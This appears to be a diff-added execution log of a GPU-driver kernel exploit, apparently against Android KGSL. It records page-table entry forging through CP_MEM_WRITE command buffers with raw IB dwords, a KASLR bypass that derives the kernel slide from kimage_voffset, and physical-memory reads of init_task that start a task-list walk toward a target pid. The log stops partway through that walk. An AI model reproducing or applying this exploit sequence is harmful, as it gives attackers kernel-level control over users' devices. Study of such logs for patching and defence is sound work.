+  [ioctl] WAITTIMESTAMP_CTXTID         cmd=0x400c0907 rc=0 waited=1 ms -> batch retired [tel]
+[tel] chunk 1: pages  32.. 63 (1088 entries, 10889 dwords) retired
+  [ioctl] GPU_COMMAND                  cmd=0xc040094a rc=0 -> timestamp=4 [tel, 10889 dwords]
+  [ioctl] WAITTIMESTAMP_CTXTID         cmd=0x400c0907 rc=0 waited=1 ms -> batch retired [tel]
+[tel] chunk 2: pages  64.. 95 (1088 entries, 10889 dwords) retired
+  [ioctl] GPU_COMMAND                  cmd=0xc040094a rc=0 -> timestamp=5 [tel, 10889 dwords]
+  [ioctl] WAITTIMESTAMP_CTXTID         cmd=0x400c0907 rc=0 waited=1 ms -> batch retired [tel]
+[tel] chunk 3: pages  96..127 (1088 entries, 10889 dwords) retired
+  [ioctl] GPU_COMMAND                  cmd=0xc040094a rc=0 -> timestamp=6 [tel, 10889 dwords]
+  [ioctl] WAITTIMESTAMP_CTXTID         cmd=0x400c0907 rc=0 waited=1 ms -> batch retired [tel]
+[tel] chunk 4: pages 128..159 (1088 entries, 10889 dwords) retired
+  [ioctl] GPU_COMMAND                  cmd=0xc040094a rc=0 -> timestamp=7 [tel, 10889 dwords]
+  [ioctl] WAITTIMESTAMP_CTXTID         cmd=0x400c0907 rc=0 waited=1 ms -> batch retired [tel]
+[tel] chunk 5: pages 160..191 (1088 entries, 10889 dwords) retired
+  [ioctl] GPU_COMMAND                  cmd=0xc040094a rc=0 -> timestamp=8 [tel, 10889 dwords]
+  [ioctl] WAITTIMESTAMP_CTXTID         cmd=0x400c0907 rc=0 waited=1 ms -> batch retired [tel]
+[tel] chunk 6: pages 192..223 (1088 entries, 10889 dwords) retired
+  [ioctl] GPU_COMMAND                  cmd=0xc040094a rc=0 -> timestamp=9 [tel, 10889 dwords]
+  [ioctl] WAITTIMESTAMP_CTXTID         cmd=0x400c0907 rc=0 waited=1 ms -> batch retired [tel]
+[tel] chunk 7: pages 224..255 (1088 entries, 10889 dwords) retired
+  [ioctl] GPU_COMMAND                  cmd=0xc040094a rc=0 -> timestamp=10 [tel, 10889 dwords]
+  [ioctl] WAITTIMESTAMP_CTXTID         cmd=0x400c0907 rc=0 waited=1 ms -> batch retired [tel]
+[tel] chunk 8: pages 256..287 (1088 entries, 10889 dwords) retired
+  [ioctl] GPU_COMMAND                  cmd=0xc040094a rc=0 -> timestamp=11 [tel, 10889 dwords]
+  [ioctl] WAITTIMESTAMP_CTXTID         cmd=0x400c0907 rc=0 waited=1 ms -> batch retired [tel]
+[tel] chunk 9: pages 288..319 (1088 entries, 10889 dwords) retired
+  [ioctl] GPU_COMMAND                  cmd=0xc040094a rc=0 -> timestamp=12 [tel, 10889 dwords]
+  [ioctl] WAITTIMESTAMP_CTXTID         cmd=0x400c0907 rc=0 waited=1 ms -> batch retired [tel]
+[tel] chunk 10: pages 320..351 (1088 entries, 10889 dwords) retired
+  [ioctl] GPU_COMMAND                  cmd=0xc040094a rc=0 -> timestamp=13 [tel, 10889 dwords]
+  [ioctl] WAITTIMESTAMP_CTXTID         cmd=0x400c0907 rc=0 waited=1 ms -> batch retired [tel]
+[tel] chunk 11: pages 352..383 (1088 entries, 10889 dwords) retired
+  [ioctl] GPU_COMMAND                  cmd=0xc040094a rc=0 -> timestamp=14 [tel, 10889 dwords]
+  [ioctl] WAITTIMESTAMP_CTXTID         cmd=0x400c0907 rc=0 waited=1 ms -> batch retired [tel]
+[tel] chunk 12: pages 384..415 (1088 entries, 10889 dwords) retired
+  [ioctl] GPU_COMMAND                  cmd=0xc040094a rc=0 -> timestamp=15 [tel, 10889 dwords]
+  [ioctl] WAITTIMESTAMP_CTXTID         cmd=0x400c0907 rc=0 waited=1 ms -> batch retired [tel]
+[tel] chunk 13: pages 416..447 (1088 entries, 10889 dwords) retired
+  [ioctl] GPU_COMMAND                  cmd=0xc040094a rc=0 -> timestamp=16 [tel, 10889 dwords]
+  [ioctl] WAITTIMESTAMP_CTXTID         cmd=0x400c0907 rc=0 waited=0 ms -> batch retired [tel]
+[tel] chunk 14: pages 448..479 (1088 entries, 10889 dwords) retired
+  [ioctl] GPU_COMMAND                  cmd=0xc040094a rc=0 -> timestamp=17 [tel, 10889 dwords]
+  [ioctl] WAITTIMESTAMP_CTXTID         cmd=0x400c0907 rc=0 waited=0 ms -> batch retired [tel]
+[tel] chunk 15: pages 480..511 (1088 entries, 10889 dwords) retired
+[cand 0] page=  0 e0=0x00e800010c874f53 e8=0x016000008273bfd3 qs_present=22/22 qn_zero=11/11 strict=1
+[cand 1] page=  1 e0=0x00e800010c88af53 e8=0x016000008273bfd3 qs_present=22/22 qn_zero=11/11 strict=1
+[cand 2] page=  2 e0=0x00e800010c732f53 e8=0x016000008273bfd3 qs_present=22/22 qn_zero=11/11 strict=1
+[cand 3] page=  3 e0=0x00e8000097f17f53 e8=0x016000008273bfd3 qs_present=22/22 qn_zero=11/11 strict=1
+[cand 4] page=  4 e0=0x00e800010c75cf53 e8=0x016000008273bfd3 qs_present=22/22 qn_zero=11/11 strict=1
+[cand 5] page=  5 e0=0x00e800010c772f53 e8=0x016000008273bfd3 qs_present=22/22 qn_zero=11/11 strict=1
+[cand 6] page=  6 e0=0x00e800010c788f53 e8=0x016000008273bfd3 qs_present=22/22 qn_zero=11/11 strict=1
+[cand 7] page=  7 e0=0x00e800010c79ef53 e8=0x016000008273bfd3 qs_present=22/22 qn_zero=11/11 strict=1
+[cand 8] page=  8 e0=0x00e800010c7b4f53 e8=0x016000008273bfd3 qs_present=22/22 qn_zero=11/11 strict=1
+[cand 9] page=  9 e0=0x00e800010c7e9f53 e8=0x016000008273bfd3 qs_present=22/22 qn_zero=11/11 strict=1
+[cand 10] page= 10 e0=0x00e800010c7fff53 e8=0x016000008273bfd3 qs_present=22/22 qn_zero=11/11 strict=1
+[cand 11] page= 11 e0=0x00e800010c015f53 e8=0x016000008273bfd3 qs_present=22/22 qn_zero=11/11 strict=1
+[cand 12] page= 12 e0=0x00e800010c02bf53 e8=0x016000008273bfd3 qs_present=22/22 qn_zero=11/11 strict=1
+[cand 13] page= 13 e0=0x00e800010c041f53 e8=0x016000008273bfd3 qs_present=22/22 qn_zero=11/11 strict=1
+[cand 14] page= 14 e0=0x00e800010c057f53 e8=0x016000008273bfd3 qs_present=22/22 qn_zero=11/11 strict=1
+[cand 15] page= 15 e0=0x00e800010c06df53 e8=0x016000008273bfd3 qs_present=22/22 qn_zero=11/11 strict=1
+[cand 16] page= 16 e0=0x00e800010c083f53 e8=0x016000008273bfd3 qs_present=22/22 qn_zero=11/11 strict=1
+[cand 17] page= 17 e0=0x00e800010c099f53 e8=0x016000008273bfd3 qs_present=22/22 qn_zero=11/11 strict=1
+[cand 18] page=146 e0=0x00e800010c5b3f53 e8=0x016000008273bfd3 qs_present=22/22 qn_zero=11/11 strict=1
+[cand 19] page=147 e0=0x00e800010c5c9f53 e8=0x016000008273bfd3 qs_present=22/22 qn_zero=11/11 strict=1
+[cand 20] page=148 e0=0x00e800010c5dff53 e8=0x016000008273bfd3 qs_present=22/22 qn_zero=11/11 strict=1
+[cand 21] page=149 e0=0x00e800010c5f5f53 e8=0x016000008273bfd3 qs_present=22/22 qn_zero=11/11 strict=1
+[cand 22] page=150 e0=0x00e800010c60bf53 e8=0x016000008273bfd3 qs_present=22/22 qn_zero=11/11 strict=1
+[cand 23] page=151 e0=0x00e800010c621f53 e8=0x016000008273bfd3 qs_present=22/22 qn_zero=11/11 strict=1
+[cand 24] page=152 e0=0x00e800010c637f53 e8=0x016000008273bfd3 qs_present=22/22 qn_zero=11/11 strict=1
+[cand 25] page=153 e0=0x00e800010c64df53 e8=0x016000008273bfd3 qs_present=22/22 qn_zero=11/11 strict=1
+[cand 26] page=154 e0=0x00e800010c663f53 e8=0x016000008273bfd3 qs_present=22/22 qn_zero=11/11 strict=1
+[cand 27] page=155 e0=0x00e800010c679f53 e8=0x016000008273bfd3 qs_present=22/22 qn_zero=11/11 strict=1
+[cand 28] page=156 e0=0x00e800010c68ff53 e8=0x016000008273bfd3 qs_present=22/22 qn_zero=11/11 strict=1
+[cand 29] page=157 e0=0x00e800010c6a5f53 e8=0x016000008273bfd3 qs_present=22/22 qn_zero=11/11 strict=1
+[cand 30] page=158 e0=0x00e800010c6bbf53 e8=0x016000008273bfd3 qs_present=22/22 qn_zero=11/11 strict=1
+[cand 31] page=159 e0=0x00e800010c6d1f53 e8=0x016000008273bfd3 qs_present=22/22 qn_zero=11/11 strict=1
+[cand 32] page=160 e0=0x00e800010c6e7f53 e8=0x016000008273bfd3 qs_present=22/22 qn_zero=11/11 strict=1
+[cand 33] page=161 e0=0x00e800010c6fdf53 e8=0x016000008273bfd3 qs_present=22/22 qn_zero=11/11 strict=1
+[cand 34] page=162 e0=0x00e800010c505f53 e8=0x016000008273bfd3 qs_present=22/22 qn_zero=11/11 strict=1
+[cand 35] page=163 e0=0x00e800010c51bf53 e8=0x016000008273bfd3 qs_present=22/22 qn_zero=11/11 strict=1
+[cand 36] page=164 e0=0x00e800010c531f53 e8=0x016000008273bfd3 qs_present=22/22 qn_zero=11/11 strict=1
+[cand 37] page=165 e0=0x00e800010c547f53 e8=0x016000008273bfd3 qs_present=22/22 qn_zero=11/11 strict=1
+[cand 38] page=166 e0=0x00e800010c55df53 e8=0x016000008273bfd3 qs_present=22/22 qn_zero=11/11 strict=1
+[cand 39] page=167 e0=0x00e800010c573f53 e8=0x016000008273bfd3 qs_present=22/22 qn_zero=11/11 strict=1
+[cand 40] page=168 e0=0x00e800010c587f53 e8=0x016000008273bfd3 qs_present=22/22 qn_zero=11/11 strict=1
+[cand 41] page=169 e0=0x00e800010c59df53 e8=0x016000008273bfd3 qs_present=22/22 qn_zero=11/11 strict=1
+[cand 42] page=170 e0=0x00e800010c848f53 e8=0x016000008273bfd3 qs_present=22/22 qn_zero=11/11 strict=1
+[cand 43] page=171 e0=0x00e800010c832f53 e8=0x016000008273bfd3 qs_present=22/22 qn_zero=11/11 strict=1
+[cand 44] page=172 e0=0x00e800010c81cf53 e8=0x016000008273bfd3 qs_present=22/22 qn_zero=11/11 strict=1
+[cand 45] page=173 e0=0x00e800010c806f53 e8=0x016000008273bfd3 qs_present=22/22 qn_zero=11/11 strict=1
+[cand 46] page=174 e0=0x00e800010cfd1f53 e8=0x016000008273bfd3 qs_present=22/22 qn_zero=11/11 strict=1
+[cand 47] page=175 e0=0x00e800010cfbbf53 e8=0x016000008273bfd3 qs_present=22/22 qn_zero=11/11 strict=1
+[cand 48] page=176 e0=0x00e800010cfa5f53 e8=0x016000008273bfd3 qs_present=22/22 qn_zero=11/11 strict=1
+[cand 49] page=177 e0=0x00e800010cf8ff53 e8=0x016000008273bfd3 qs_present=22/22 qn_zero=11/11 strict=1
+[cand 50] page=178 e0=0x00e800010cf79f53 e8=0x016000008273bfd3 qs_present=22/22 qn_zero=11/11 strict=1
+[cand 51] page=179 e0=0x00e800010cf63f53 e8=0x016000008273bfd3 qs_present=22/22 qn_zero=11/11 strict=1
+[cand 52] page=180 e0=0x00e800010cf4df53 e8=0x016000008273bfd3 qs_present=22/22 qn_zero=11/11 strict=1
+[cand 53] page=181 e0=0x00e800010cf37f53 e8=0x016000008273bfd3 qs_present=22/22 qn_zero=11/11 strict=1
+[cand 54] page=182 e0=0x00e800010cf21f53 e8=0x016000008273bfd3 qs_present=22/22 qn_zero=11/11 strict=1
+[cand 55] page=183 e0=0x00e800010cf0bf53 e8=0x016000008273bfd3 qs_present=22/22 qn_zero=11/11 strict=1
+[cand 56] page=184 e0=0x00e800010cef5f53 e8=0x016000008273bfd3 qs_present=22/22 qn_zero=11/11 strict=1
+[cand 57] page=185 e0=0x00e800010cedff53 e8=0x016000008273bfd3 qs_present=22/22 qn_zero=11/11 strict=1
+[cand 58] page=186 e0=0x00e800010cec9f53 e8=0x016000008273bfd3 qs_present=22/22 qn_zero=11/11 strict=1
+[cand 59] page=187 e0=0x00e800010ceb5f53 e8=0x016000008273bfd3 qs_present=22/22 qn_zero=11/11 strict=1
+[cand 60] page=190 e0=0x00e800010ce9ff53 e8=0x016000008273bfd3 qs_present=22/22 qn_zero=11/11 strict=1
+[cand 61] page=191 e0=0x00e800010ce89f53 e8=0x016000008273bfd3 qs_present=22/22 qn_zero=11/11 strict=1
+[cand 62] page=192 e0=0x00e800010ce73f53 e8=0x016000008273bfd3 qs_present=22/22 qn_zero=11/11 strict=1
+[cand 63] page=193 e0=0x00e800010ce5df53 e8=0x016000008273bfd3 qs_present=22/22 qn_zero=11/11 strict=1
+[4] classify zero=139 RW-pte=370 RO-special=0 table=1 other=2 ; candidates=370 (strict=370)  [pages=512]
+    (306 more candidates not printed)
+[sample] page=  0 e0=0x00e800010c874f53 class=RW-pte
+[sample] page=  1 e0=0x00e800010c88af53 class=RW-pte
+[sample] page=  2 e0=0x00e800010c732f53 class=RW-pte
+[sample] page=  3 e0=0x00e8000097f17f53 class=RW-pte
+[sample] page=  4 e0=0x00e800010c75cf53 class=RW-pte
+[sample] page=  5 e0=0x00e800010c772f53 class=RW-pte
+[sample] page=  6 e0=0x00e800010c788f53 class=RW-pte
+[sample] page=  7 e0=0x00e800010c79ef53 class=RW-pte
+
+[attempt 4] V4 STAGE OK: trigger OK + [2] destroyed=1 + candidates=370 (strict=370) of 512 pages.
+             -> continuing in-process into the V5 ownership proof (do NOT park yet).
+
+[V5] ownership proof: candidates=370 (strict=370); max 16 p[9]-write tries; only slot 9 is ever written
+  [ioctl] GPU_COMMAND                  cmd=0xc040094a rc=0 -> timestamp=18 [proof-rd, 349 dwords]
+  [ioctl] WAITTIMESTAMP_CTXTID         cmd=0x400c0907 rc=0 waited=0 ms -> batch retired [proof-rd]
+[5.c0] page=  0 FULL-SIG MATCH (qs=22/22 qnz=11/11 e0=0x00e800010c874f53 low12=0xf53 e8=0x016000008273bfd3 low12=0xfd3)
+[5.c0] p[9] := p[0]: gpuaddr 0x00000000b0400048 <- 0x00e800010c874f53 (was 0x0000000000000000); gw64 high-then-low
+[gw64] p9=p0: 0x00e800010c874f53 -> gpuaddr 0x00000000b0400048 (high 0x00e80001 first, then low 0x0c874f53)
+[gw32] CP_MEM_WRITE 0x00e80001 -> gpuaddr 0x00000000b040004c (+ CACHE_FLUSH_TS + mark; 13-dword IB)
+       IB dwords: 703d8003 b040004c 00000000 00e80001 70460004 0000001c 00310000 00000000 00000000 703d8003 00310000 00000000 600d0001
+  [ioctl] GPU_COMMAND                  cmd=0xc040094a rc=0 -> timestamp=19 [gw32, 13 dwords]
+  [ioctl] WAITTIMESTAMP_CTXTID         cmd=0x400c0907 rc=0 waited=0 ms -> batch retired [gw32]
+[gw32] CP_MEM_WRITE 0x0c874f53 -> gpuaddr 0x00000000b0400048 (+ CACHE_FLUSH_TS + mark; 13-dword IB)
+       IB dwords: 703d8003 b0400048 00000000 0c874f53 70460004 0000001c 00310000 00000000 00000000 703d8003 00310000 00000000 600d0001
+  [ioctl] GPU_COMMAND                  cmd=0xc040094a rc=0 -> timestamp=20 [gw32, 13 dwords]
+  [ioctl] WAITTIMESTAMP_CTXTID         cmd=0x400c0907 rc=0 waited=0 ms -> batch retired [gw32]
+[5.c0] SETTLE: thrash 8 MiB, then mincore over 512 regions (len 0xa000, vec[9])
+[gw64] p9=restore: 0x0000000000000000 -> gpuaddr 0x00000000b0400048 (high 0x00000000 first, then low 0x00000000)
+[gw32] CP_MEM_WRITE 0x00000000 -> gpuaddr 0x00000000b040004c (+ CACHE_FLUSH_TS + mark; 13-dword IB)
+       IB dwords: 703d8003 b040004c 00000000 00000000 70460004 0000001c 00310000 00000000 00000000 703d8003 00310000 00000000 600d0001
+  [ioctl] GPU_COMMAND                  cmd=0xc040094a rc=0 -> timestamp=21 [gw32, 13 dwords]
+  [ioctl] WAITTIMESTAMP_CTXTID         cmd=0x400c0907 rc=0 waited=0 ms -> batch retired [gw32]
+[gw32] CP_MEM_WRITE 0x00000000 -> gpuaddr 0x00000000b0400048 (+ CACHE_FLUSH_TS + mark; 13-dword IB)
+       IB dwords: 703d8003 b0400048 00000000 00000000 70460004 0000001c 00310000 00000000 00000000 703d8003 00310000 00000000 600d0001
+  [ioctl] GPU_COMMAND                  cmd=0xc040094a rc=0 -> timestamp=22 [gw32, 13 dwords]
+  [ioctl] WAITTIMESTAMP_CTXTID         cmd=0x400c0907 rc=0 waited=0 ms -> batch retired [gw32]
+[5.c0] mincore idx9: flipped_regions=1 first=245 errors=0
+[5.c0] restore check: p[9] restored to 0x0000000000000000; after SETTLE mincore flipped_regions=0 (expect 0) -> RESTORE OK
+
+[attempt 4] V5 GO: ownership proof OK -- owner region=245 (rb=0x6ea00000), candidate page=0, e0=0x00e800010c874f53, e8=0x016000008273bfd3
+             p[9] was set to p[0] (gw64 high-then-low), mincore vec[9] flipped 1 over 512 regions (flipped_regions=1),
+             then p[9] was restored to 0. V7 continues in-process with the oracle bootstrap (do NOT park yet).
+
+[V7AUTO] no --slide given -> read kimage_voffset through the proven PTE page
+[V7AUTO] pa_zero=0x000000008273b000 ; S_EMPTY_ZERO_PAGE-S_KIMAGE_VOFFSET=0x3345f8 -> pa(kv_var)=0x0000000082406000
+[gw64] map_pa: 0x01e8000082406fd3 -> gpuaddr 0x00000000b0400050 (high 0x01e80000 first, then low 0x82406fd3)
+[gw32] CP_MEM_WRITE 0x01e80000 -> gpuaddr 0x00000000b0400054 (+ CACHE_FLUSH_TS + mark; 13-dword IB)
+       IB dwords: 703d8003 b0400054 00000000 01e80000 70460004 0000001c 00310000 00000000 00000000 703d8003 00310000 00000000 600d0001
+  [ioctl] GPU_COMMAND                  cmd=0xc040094a rc=0 -> timestamp=23 [gw32, 13 dwords]
+  [ioctl] WAITTIMESTAMP_CTXTID         cmd=0x400c0907 rc=0 waited=0 ms -> batch retired [gw32]
+[gw32] CP_MEM_WRITE 0x82406fd3 -> gpuaddr 0x00000000b0400050 (+ CACHE_FLUSH_TS + mark; 13-dword IB)
+       IB dwords: 703d8003 b0400050 00000000 82406fd3 70460004 0000001c 00310000 00000000 00000000 703d8003 00310000 00000000 600d0001
+  [ioctl] GPU_COMMAND                  cmd=0xc040094a rc=0 -> timestamp=24 [gw32, 13 dwords]
+  [ioctl] WAITTIMESTAMP_CTXTID         cmd=0x400c0907 rc=0 waited=0 ms -> batch retired [gw32]
+[V7AUTO] map_pa(0x82406000) -> slot=10 user VA=0x6ea0a000 ; reading +0xa08
+[V7AUTO] kimage_voffset variable = 0xffffff91b6400000
+[V7AUTO] slide = kv + pa_zero - empty_zero_page = 0x000000122e400000 (2MiB aligned=1, below 512GiB=1)
+[V7AUTO] pa(_text) from slide = 0x0000000080080000 ; from pa_zero = 0x0000000080080000 -> MATCH
+[V7AUTO] KGSL_V14_SLIDE=0x000000122e400000
+
+[V7] ==== zero-page oracle bootstrap (slide=0x000000122e400000) ====
+[V7] va_zero = empty_zero_page+slide = 0xffffff9238b3b000 ; pa_zero = e8 & PA_MASK = 0x000000008273b000
+[V7] kimage_voffset = va_zero - pa_zero = 0xffffff91b6400000 (2MiB-aligned=1)
+[V7] va_text = _text+slide = 0xffffff9236480000 -> pa_text = va_text - kv = 0x0000000080080000 (page aligned=1)
+[gw64] map_pa: 0x01e8000080080fd3 -> gpuaddr 0x00000000b0400058 (high 0x01e80000 first, then low 0x80080fd3)
+[gw32] CP_MEM_WRITE 0x01e80000 -> gpuaddr 0x00000000b040005c (+ CACHE_FLUSH_TS + mark; 13-dword IB)
+       IB dwords: 703d8003 b040005c 00000000 01e80000 70460004 0000001c 00310000 00000000 00000000 703d8003 00310000 00000000 600d0001
+  [ioctl] GPU_COMMAND                  cmd=0xc040094a rc=0 -> timestamp=25 [gw32, 13 dwords]
+  [ioctl] WAITTIMESTAMP_CTXTID         cmd=0x400c0907 rc=0 waited=0 ms -> batch retired [gw32]
+[gw32] CP_MEM_WRITE 0x80080fd3 -> gpuaddr 0x00000000b0400058 (+ CACHE_FLUSH_TS + mark; 13-dword IB)
+       IB dwords: 703d8003 b0400058 00000000 80080fd3 70460004 0000001c 00310000 00000000 00000000 703d8003 00310000 00000000 600d0001
+  [ioctl] GPU_COMMAND                  cmd=0xc040094a rc=0 -> timestamp=26 [gw32, 13 dwords]
+  [ioctl] WAITTIMESTAMP_CTXTID         cmd=0x400c0907 rc=0 waited=0 ms -> batch retired [gw32]
+[V7.1] map_pa(pa_text page 0x80080000) -> slot=11, user VA=0x6ea0b000 (fresh cold slot)
+[V7.1] _text[0..15] actual  : 00006614000000000000080000000000
+[V7.1] _text[0..15] expected: 00006614000000000000080000000000  (kernel.elf @ _text)
+[V7.1] _text16 compare -> MATCH
+[gw64] map_pa: 0x01e8000082406fd3 -> gpuaddr 0x00000000b0400060 (high 0x01e80000 first, then low 0x82406fd3)
+[gw32] CP_MEM_WRITE 0x01e80000 -> gpuaddr 0x00000000b0400064 (+ CACHE_FLUSH_TS + mark; 13-dword IB)
+       IB dwords: 703d8003 b0400064 00000000 01e80000 70460004 0000001c 00310000 00000000 00000000 703d8003 00310000 00000000 600d0001
+  [ioctl] GPU_COMMAND                  cmd=0xc040094a rc=0 -> timestamp=27 [gw32, 13 dwords]
+  [ioctl] WAITTIMESTAMP_CTXTID         cmd=0x400c0907 rc=0 waited=0 ms -> batch retired [gw32]
+[gw32] CP_MEM_WRITE 0x82406fd3 -> gpuaddr 0x00000000b0400060 (+ CACHE_FLUSH_TS + mark; 13-dword IB)
+       IB dwords: 703d8003 b0400060 00000000 82406fd3 70460004 0000001c 00310000 00000000 00000000 703d8003 00310000 00000000 600d0001
+  [ioctl] GPU_COMMAND                  cmd=0xc040094a rc=0 -> timestamp=28 [gw32, 13 dwords]
+  [ioctl] WAITTIMESTAMP_CTXTID         cmd=0x400c0907 rc=0 waited=0 ms -> batch retired [gw32]
+[V7.2] kimage_voffset var @0xffffff9238806a08 (pa 0x82406000) = 0xffffff91b6400000 ; computed = 0xffffff91b6400000 -> MATCH
+[gw64] map_pa: 0x01e8000082406fd3 -> gpuaddr 0x00000000b0400068 (high 0x01e80000 first, then low 0x82406fd3)
+[gw32] CP_MEM_WRITE 0x01e80000 -> gpuaddr 0x00000000b040006c (+ CACHE_FLUSH_TS + mark; 13-dword IB)
+       IB dwords: 703d8003 b040006c 00000000 01e80000 70460004 0000001c 00310000 00000000 00000000 703d8003 00310000 00000000 600d0001
+  [ioctl] GPU_COMMAND                  cmd=0xc040094a rc=0 -> timestamp=29 [gw32, 13 dwords]
+  [ioctl] WAITTIMESTAMP_CTXTID         cmd=0x400c0907 rc=0 waited=0 ms -> batch retired [gw32]
+[gw32] CP_MEM_WRITE 0x82406fd3 -> gpuaddr 0x00000000b0400068 (+ CACHE_FLUSH_TS + mark; 13-dword IB)
+       IB dwords: 703d8003 b0400068 00000000 82406fd3 70460004 0000001c 00310000 00000000 00000000 703d8003 00310000 00000000 600d0001
+  [ioctl] GPU_COMMAND                  cmd=0xc040094a rc=0 -> timestamp=30 [gw32, 13 dwords]
+  [ioctl] WAITTIMESTAMP_CTXTID         cmd=0x400c0907 rc=0 waited=0 ms -> batch retired [gw32]
+[V8.1] memstart_addr @0xffffff92388069f8 (pa 0x82406000) = 0xfffffffd40000000 (s64 -11811160064) ; &0x3fffffff==0 -> 1
+[gw64] map_pa: 0x01e8000082415fd3 -> gpuaddr 0x00000000b0400070 (high 0x01e80000 first, then low 0x82415fd3)
+[gw32] CP_MEM_WRITE 0x01e80000 -> gpuaddr 0x00000000b0400074 (+ CACHE_FLUSH_TS + mark; 13-dword IB)
+       IB dwords: 703d8003 b0400074 00000000 01e80000 70460004 0000001c 00310000 00000000 00000000 703d8003 00310000 00000000 600d0001
+  [ioctl] GPU_COMMAND                  cmd=0xc040094a rc=0 -> timestamp=31 [gw32, 13 dwords]
+  [ioctl] WAITTIMESTAMP_CTXTID         cmd=0x400c0907 rc=0 waited=0 ms -> batch retired [gw32]
+[gw32] CP_MEM_WRITE 0x82415fd3 -> gpuaddr 0x00000000b0400070 (+ CACHE_FLUSH_TS + mark; 13-dword IB)
+       IB dwords: 703d8003 b0400070 00000000 82415fd3 70460004 0000001c 00310000 00000000 00000000 703d8003 00310000 00000000 600d0001
+  [ioctl] GPU_COMMAND                  cmd=0xc040094a rc=0 -> timestamp=32 [gw32, 13 dwords]
+  [ioctl] WAITTIMESTAMP_CTXTID         cmd=0x400c0907 rc=0 waited=0 ms -> batch retired [gw32]
+[V8.2] init_task @0xffffff9238815690 : state=0x0000000000000002 ; tasks.next(off 0x500)=0xffffffc4b6688500 (legacy 0x4f8=0)
+[V8.3] tasks.next=0xffffffc4b6688500 (linear=1) -> pa_x=0x00000001f6688500 ((va & ~PAGE_OFFSET) + memstart formula)
+[gw64] map_pa: 0x01e80001f6688fd3 -> gpuaddr 0x00000000b0400078 (high 0x01e80001 first, then low 0xf6688fd3)
+[gw32] CP_MEM_WRITE 0x01e80001 -> gpuaddr 0x00000000b040007c (+ CACHE_FLUSH_TS + mark; 13-dword IB)
+       IB dwords: 703d8003 b040007c 00000000 01e80001 70460004 0000001c 00310000 00000000 00000000 703d8003 00310000 00000000 600d0001
+  [ioctl] GPU_COMMAND                  cmd=0xc040094a rc=0 -> timestamp=33 [gw32, 13 dwords]
+  [ioctl] WAITTIMESTAMP_CTXTID         cmd=0x400c0907 rc=0 waited=0 ms -> batch retired [gw32]
+[gw32] CP_MEM_WRITE 0xf6688fd3 -> gpuaddr 0x00000000b0400078 (+ CACHE_FLUSH_TS + mark; 13-dword IB)
+       IB dwords: 703d8003 b0400078 00000000 f6688fd3 70460004 0000001c 00310000 00000000 00000000 703d8003 00310000 00000000 600d0001
+  [ioctl] GPU_COMMAND                  cmd=0xc040094a rc=0 -> timestamp=34 [gw32, 13 dwords]
+  [ioctl] WAITTIMESTAMP_CTXTID         cmd=0x400c0907 rc=0 waited=0 ms -> batch retired [gw32]
+[V8.3] mapped direct-map page -> slot=15 va=0x6ea0f000 ; node.next=0xffffffc4b6689300 ; node.prev=0xffffff9238815b90
+[V8.3] expect node.prev == &init_task.tasks == 0xffffff9238815b90 -> MATCH (direct map formula OK)
+[V8.4] va_lin(_text page) = PAGE_OFFSET + pa_text - memstart = 0xffffffc340080000 ; round-trip pa = 0x0000000080080000 -> MATCH
+[gw64] map_pa: 0x01e8000080080fd3 -> gpuaddr 0x00000000b0400088 (high 0x01e80000 first, then low 0x80080fd3)
+[gw32] CP_MEM_WRITE 0x01e80000 -> gpuaddr 0x00000000b040008c (+ CACHE_FLUSH_TS + mark; 13-dword IB)
+       IB dwords: 703d8003 b040008c 00000000 01e80000 70460004 0000001c 00310000 00000000 00000000 703d8003 00310000 00000000 600d0001
+  [ioctl] GPU_COMMAND                  cmd=0xc040094a rc=0 -> timestamp=35 [gw32, 13 dwords]
+  [ioctl] WAITTIMESTAMP_CTXTID         cmd=0x400c0907 rc=0 waited=0 ms -> batch retired [gw32]
+[gw32] CP_MEM_WRITE 0x80080fd3 -> gpuaddr 0x00000000b0400088 (+ CACHE_FLUSH_TS + mark; 13-dword IB)
+       IB dwords: 703d8003 b0400088 00000000 80080fd3 70460004 0000001c 00310000 00000000 00000000 703d8003 00310000 00000000 600d0001
+  [ioctl] GPU_COMMAND                  cmd=0xc040094a rc=0 -> timestamp=36 [gw32, 13 dwords]
+  [ioctl] WAITTIMESTAMP_CTXTID         cmd=0x400c0907 rc=0 waited=0 ms -> batch retired [gw32]
+[V8.4] linear-alias read of pa_text -> MATCH (same 16 bytes)
+
+[attempt 4] V7 GO: oracle bootstrap OK.
+             V7: kv=0xffffff91b6400000, pa_zero=0x8273b000, pa_text=0x80080000, _text16 MATCH, kimage_voffset var == computed
+             V8: memstart=0xfffffffd40000000 (1GiB aligned), init_task readable, direct-map read MATCH, linear alias MATCH
+             Forged slots so far: 7. V9 continues in-process (do NOT park yet).
+
+[V9] ==== taskwalk: &init_task.tasks=0xffffff9238815b90 (off 0x500) ; find worker pid 7523 ====
+[gw64] kmap: 0x01e8000082415fd3 -> gpuaddr 0x00000000b0400090 (high 0x01e80000 first, then low 0x82415fd3)
+[gw32] CP_MEM_WRITE 0x01e80000 -> gpuaddr 0x00000000b0400094 (+ CACHE_FLUSH_TS + mark; 13-dword IB)
+       IB dwords: 703d8003 b0400094 00000000 01e80000 70460004 0000001c 00310000 00000000 00000000 703d8003 00310000 00000000 600d0001
+  [ioctl] GPU_COMMAND                  cmd=0xc040094a rc=0 -> timestamp=37 [gw32, 13 dwords]
+  [ioctl] WAITTIMESTAMP_CTXTID         cmd=0x400c0907 rc=0 waited=0 ms -> batch retired [gw32]
+[gw32] CP_MEM_WRITE 0x82415fd3 -> gpuaddr 0x00000000b0400090 (+ CACHE_FLUSH_TS + mark; 13-dword IB)
+       IB dwords: 703d8003 b0400090 00000000 82415fd3 70460004 0000001c 00310000 00000000 00000000 703d8003 00310000 00000000 600d0001
+  [ioctl] GPU_COMMAND                  cmd=0xc040094a rc=0 -> timestamp=38 [gw32, 13 dwords]
+  [ioctl] WAITTIMESTAMP_CTXTID         cmd=0x400c0907 rc=0 waited=1 ms -> batch retired [gw32]
+[V9] init_task.tasks.prev (tail, most recent) = 0xffffffc466a32100
+[gw64] kmap: 0x01e80001a6a32fd3 -> gpuaddr 0x00000000b0400098 (high 0x01e80001 first, then low 0xa6a32fd3)
+[gw32] CP_MEM_WRITE 0x01e80001 -> gpuaddr 0x00000000b040009c (+ CACHE_FLUSH_TS + mark; 13-dword IB)
+       IB dwords: 703d8003 b040009c 00000000 01e80001 70460004 0000001c 00310000 00000000 00000000 703d8003 00310000 00000000 600d0001
+  [ioctl] GPU_COMMAND                  cmd=0xc040094a rc=0 -> timestamp=39 [gw32, 13 dwords]
